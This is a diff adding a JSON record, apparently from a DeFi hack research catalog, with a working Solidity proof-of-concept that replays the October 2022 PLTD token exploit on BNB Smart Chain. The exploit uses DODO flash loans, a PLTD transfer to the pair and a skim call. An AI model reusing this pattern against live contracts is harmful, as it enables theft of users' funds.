@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20221001_pltd",
+  "slug": "pltd_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "PLTD",
+  "attack_date": "2022-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "PLTD - Smart-Contract-Vulnerability",
+  "poc_template": "//SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1582181583343484928\n// TX\n// https://bscscan.com/tx/0x8385625e9d8011f4ad5d023d64dc7985f0315b6a4be37424c7212fe4c10dafe0\n\ncontract ContractTest is Test {\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 PLTD = IERC20(0x29b2525e11BC0B0E9E59f705F318601eA6756645);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x4397C76088db8f16C15455eB943Dd11F2DF56545);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    address constant dodo1 = 0xD7B7218D778338Ea05f5Ecce82f86D365E25dBCE;\n    address constant dodo2 = 0x9ad32e3054268B849b84a8dBcC7c8f7c52E4e69A;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 22_252_045);\n    }\n\n    function testExploit() external {\n        USDT.approve(address(Router), type(uint256).max);\n        PLTD.approve(address(Router), type(uint256).max);\n        DVM(dodo1).flashLoan(0, 220_000 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        if (msg.sender == dodo1) {\n            DVM(dodo2).flashLoan(0, 440_000 * 1e18, address(this), new bytes(1));\n            USDT.transfer(dodo1, 220_000 * 1e18);\n        }\n        if (msg.sender == dodo2) {\n            USDTToPLTD();\n            uint256 amount = PLTD.balanceOf(address(Pair));\n            PLTD.transfer(address(Pair), amount * 2 - 1);\n            Pair.skim(address(this));\n            PLTD.transfer(tx.origin, 1e18);\n            PLTDToUSDT();\n            USDT.transfer(dodo2, 440_000 * 1e18);\n        }\n    }\n\n    function USDTToPLTD() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(USDT);\n        path[1] = address(PLTD);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            660_000 * 1e18, 0, path, address(this), block.timestamp\n        );\n    }\n\n    function PLTDToUSDT() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(PLTD);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            PLTD.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-10/PLTD_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BeosinAlert/status/1582181583343484928",
+      "https://bscscan.com/tx/0x8385625e9d8011f4ad5d023d64dc7985f0315b6a4be37424c7212fe4c10dafe0"
+    ]
+  }
+}
